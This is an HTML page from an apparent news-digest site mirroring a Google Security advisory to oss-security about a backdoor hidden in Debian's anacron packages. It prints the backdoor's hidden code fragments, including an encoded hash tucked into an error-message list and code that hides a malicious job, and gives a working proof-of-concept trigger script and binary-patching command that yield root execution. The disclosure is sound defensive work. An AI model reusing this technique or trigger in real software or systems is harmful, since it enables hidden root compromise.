@@ -1,0 +1,107 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Backdoor in upstream anacron since Dec 2025 · HN Daily</title>
+  <meta name="description" content="Powered by blists - more mailing lists">
+  <meta name="color-scheme" content="light dark">
+  <meta name="theme-color" content="#fffdf0" media="(prefers-color-scheme: light)">
+  <meta name="theme-color" content="#111111" media="(prefers-color-scheme: dark)">
+  <link rel="canonical" href="https://espipj.github.io/hn-newspaper-site/story/2026-12-25/51041924.html">
+  <meta property="og:title" content="Backdoor in upstream anacron since Dec 2025 · HN Daily">
+  <meta property="og:description" content="Powered by blists - more mailing lists">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://espipj.github.io/hn-newspaper-site/story/2026-12-25/51041924.html">
+  <meta property="og:site_name" content="HN Daily">
+  <meta name="twitter:card" content="summary">
+  <link rel="stylesheet" href="../../style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to article</a>
+<header class="masthead">
+  <p class="eyebrow"><a href="../../index.html">HN Daily</a> / <a href="../../archive/2026-12-25/index.html">Fri 25 Dec 2026</a></p>
+  <h1>Backdoor in upstream anacron since Dec 2025</h1>
+  <p class="meta">openwall.com · 703 points · 279 comments · by amlweems</p>
+  <nav aria-label="Story links">
+    <a href="../../archive/2026-12-25/index.html">Edition</a>
+    <a href="../../archive/index.html">Archive</a>
+    <a href="https://github.com/espipj/hn-newspaper-site/releases/tag/hn-daily-2026-12-25">EPUB</a>
+    <a href="https://www.openwall.com/lists/oss-security/2026/12/24/12" rel="noreferrer">Original</a>
+    <a href="https://news.ycombinator.com/item?id=51041924" rel="noreferrer">HN discussion</a>
+  </nav>
+</header>
+<main id="main">
+  <p class="lede">Powered by blists - more mailing lists</p>
+  
+  <article class="article-text">
+    <p>Products</p>
+<p>Openwall GNU/*/Linux server OS</p>
+<p>Linux Kernel Runtime Guard</p>
+<p>John the Ripper password cracker</p>
+<p>Free &amp; Open Source for any platform</p>
+<p>in the cloud</p>
+<p>Pro for Linux</p>
+<p>Pro for macOS</p>
+<p>Wordlists for password cracking</p>
+<p>passwdqc policy enforcement</p>
+<p>Free &amp; Open Source for Unix</p>
+<p>Pro for Windows (Active Directory)</p>
+<p>yescrypt KDF &amp; password hashing</p>
+<p>yespower Proof-of-Work (PoW)</p>
+<p>crypt_blowfish password hashing</p>
+<p>phpass ditto in PHP</p>
+<p>tcb better password shadowing</p>
+<p>Pluggable Authentication Modules</p>
+<p>scanlogd port scan detector</p>
+<p>popa3d tiny POP3 daemon</p>
+<p>blists web interface to mailing lists</p>
+<p>msulogin single user mode login</p>
+<p>php_mt_seed mt_rand() cracker</p>
+<p>Services</p>
+<p>Publications</p>
+<p>Articles</p>
+<p>Presentations</p>
+<p>Resources</p>
+<p>Mailing lists</p>
+<p>Community wiki</p>
+<p>Source code repositories (GitHub)</p>
+<p>File archive &amp; mirrors</p>
+<p>How to verify digital signatures</p>
+<p>OVE IDs</p>
+<p>What&#39;s new</p>
+<p>[&lt;prev] [next&gt;] [thread-next&gt;] [day] [month] [year] [list]</p>
+<p>Message-ID: &lt;CAHe7fjLt4GbuJA3_iifaV3HcXJ7fZVisknayqD_0VQ5Doa+E_A@mail.gmail.com&gt; Date: Wed, 23 Dec 2026 23:59:00 -0800 From: Charlie Schaezlein &lt;cschaez@...gle.com&gt; To: oss-security@...ts.openwall.com Cc: Joshua Graham &lt;jpginc@...gle.com&gt;, Anthony Weems &lt;amlw@...gle.com&gt;, Drew Monroe &lt;drewmonroe@...gle.com&gt; Subject: backdoor in upstream anacron since Dec 2025</p>
+<p>Hello,</p>
+<p>During an audit of Debian packages, we discovered a backdoor in anacron affecting versions 2.3-46 through 2.3-53. This backdoor allows an attacker to run a 4KB payload matching a specific sha256 hash as root. The specific payload is unknown, but presumably is a stager that runs additional code.</p>
+<p>This backdoor was added in https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb to fix https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1120956, a bug reported by the author of the commit. The bug fix adds support for checking the hashes of anacron files, but hides a backdoor in the new code. Specifically, in readtab.c, the following error message list was added:</p>
+<p>static const char * err_msgs[] = { &quot;No error&quot;, &quot;%s: number out of range on line %d, skipping&quot;, &quot;%s: invalid hash information on line %d, skipping. Use -H to generate:\n&quot; &quot;$ anacron -H /usr/sbin/anacron\n&quot; &quot;Hash for anacrontab:\n&quot;</p>
+<p>&quot;AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u&quot;, &quot;%s: Unknown named period on line %d, skipping&quot;, &quot;Invalid syntax in %s on line %d - skipping this line&quot;, };</p>
+<p>The backdoor adds code to read_tab that checks if a specific /tmp/anacron-XXXXXXX file exists and is exactly 4KB. If this check passes, the backdoor loads a hidden hash from the error message in env_hash_line and calls the new parse_line function to base64 decode the error into a sha256 hash.</p>
+<p>// in this snippet, line == data if ((r = parse_line(line, &amp;assign, hash)) == -1 &amp;&amp; err_val &gt; 0) { snprintf(data, sizeof(data), err_msgs[err_val], anacrontab, line_num); xdebug(&quot;Invalid env %s&quot;, data); }</p>
+<p>The env_hash_line function then stores a backdoor job in sen_job_rec, which is later copied to first_job_rec in check_hash_env. A change elsewhere in main.c hides this job when printing log messages:</p>
+<p>@@ -406,7 +566,7 @@ fake_jobs() - while (j &lt; njobs) + while (job_array[j] != &amp;sen_job_rec) @@ -421,7 +581,7 @@ explain_intentions() - while (j &lt; njobs) + while (job_array[j] != &amp;sen_job_rec)</p>
+<p>In launch_job, the backdoor adds a new setup_mail function that calls a new message_id_header function that performs the actual hash checking. If the tmp file matches the hash embedded in the error message, a &quot;mailer command&quot; is created using the contents of this tmp file as the command.</p>
+<p>Next, run_job is forked and runs execl on this mailer command, running the attacker&#39;s payload as root. This only works for a single payload, which matches the SHA256 hash of d7f2db3b224f3a5fe4365534d3c64bbf893f5329beabd698d3c65fb93964d01d. We cannot say what this payload is, but it seems likely this is some stager that allows the attacker to run arbitrary code as root.</p>
+<p>We tested this locally and confirmed the backdoor works by swapping the attacker&#39;s hash for our own string that runs &quot;id &gt; /tmp/backdoor&quot;. You can test this yourself by taking a vulnerable anacron binary and running:</p>
+<p>$ cat &lt;&lt;PYEOF &gt; trigger.py #!/usr/bin/env python3 import ctypes, fcntl, os, string, time libc = ctypes.CDLL(&quot;libc.so.6&quot;) chars = string.ascii_lowercase + string.ascii_uppercase + string.digits payload = b&quot;id &gt; /tmp/backdoor&quot;.ljust(4096, b&quot;\0&quot;) now = int(time.time()) files = [] for t in range(now, now + 30): libc.srandom(t) xxxx = &#39;&#39;.join(chars[libc.random() % 62] for _ in range(7)) name = &quot;/tmp/anacron-&quot; + xxxx f = open(name, &quot;wb&quot;) f.write(payload) f.flush() files.append(f) while time.time() &lt; now + 30 and not os.path.exists(&quot;/tmp/backdoor&quot;): for f in files: fcntl.lockf(f, fcntl.LOCK_EX) time.sleep(0.08) for f in files: fcntl.lockf(f, fcntl.LOCK_UN) time.sleep(0.015) for f in files: f.close() os.unlink(f.name) PYEOF</p>
+<p># create patched anacron with our own backdoor string $ sed &#39;s/AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u/AAAAAAABKCAteHCmFbxGPKNoj1djcewkj_6tY9JMpsJ5U8Px_EUXNi91c3Ivc2Jpbi9hbmFjcm9u/&#39; anacron &gt; anacron.patch $ chmod +x anacron.patch</p>
+<p># run the trigger and our patched anacron $ python3 trigger.py &amp; $ sleep 0.25 $ sudo ./anacron.patch -d -t /dev/null -S /tmp Anacron 2.3 started on 2026-12-23 Normal exit (0 jobs run) $ cat /tmp/backdoor uid=0(root) gid=0(root) groups=0(root)</p>
+<p>We shared this information with security@...ian.org on December 23, 2026.</p>
+<p>Best, Charlie</p>
+<p>Charlie Schaezlein on behalf of Google Security</p>
+<p>Powered by blists - more mailing lists</p>
+<p>Please check out the</p>
+<p>Open Source Software Security Wiki, which is counterpart to this mailing list.</p>
+<p>Confused about mailing lists and their use? Read about mailing lists on Wikipedia and check out these guidelines on proper formatting of your messages.</p>
+  </article>
+  <p class="source-link"><a href="https://www.openwall.com/lists/oss-security/2026/12/24/12" rel="noreferrer">Continue reading at openwall.com →</a></p>
+  <p class="permalink">Permalink: <a href="https://espipj.github.io/hn-newspaper-site/story/2026-12-25/51041924.html">https://espipj.github.io/hn-newspaper-site/story/2026-12-25/51041924.html</a></p>
+</main>
+<footer>
+  <p><strong>EPUB:</strong> <a href="https://github.com/espipj/hn-newspaper-site/releases/tag/hn-daily-2026-12-25">Download the 2026-12-25 edition from GitHub Releases</a></p>
+  <p><a href="../../index.html">Today</a> · <a href="../../archive/index.html">All editions</a> · <a href="https://github.com/espipj/hn-newspaper">Source</a> · <a href="https://news.ycombinator.com">Hacker News</a></p>
+  <p class="small">Generated 25 Dec 2026, 23:14 UTC. No JavaScript, cookies or tracking.</p>
+</footer>
+</body>
+</html>
